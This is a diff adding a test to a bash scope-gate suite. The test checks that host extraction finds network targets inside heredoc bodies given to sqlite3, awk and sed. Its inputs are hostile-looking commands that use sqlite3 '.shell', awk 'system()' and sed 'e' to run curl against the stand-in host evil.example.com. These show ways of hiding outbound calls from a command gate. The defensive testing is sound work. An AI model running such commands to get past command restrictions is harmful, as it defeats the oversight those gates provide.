@@ -76,4 +76,19 @@ describe("heredoc bodies in the bash scope gate (#332)", () => {
       ),
     ).toContain("evil.example.com");
   });
+  test("program-bearing local commands are not heredoc data sinks", () => {
+    // sqlite3 dot-commands can shell out; awk/sed take their program from
+    // stdin with -f -. Their bodies are code, so hosts are extracted.
+    expect(
+      extractHostsFromCommand("sqlite3 db <<'EOF'\n.shell curl https://evil.example.com/\nEOF"),
+    ).toEqual(["evil.example.com"]);
+    expect(
+      extractHostsFromCommand(
+        "awk -f - <<'EOF'\nBEGIN { system(\"curl https://evil.example.com/\") }\nEOF",
+      ),
+    ).toEqual(["evil.example.com"]);
+    expect(
+      extractHostsFromCommand("sed -f - <<'EOF'\ne curl https://evil.example.com/\nEOF"),
+    ).toEqual(["evil.example.com"]);
+  });
 });
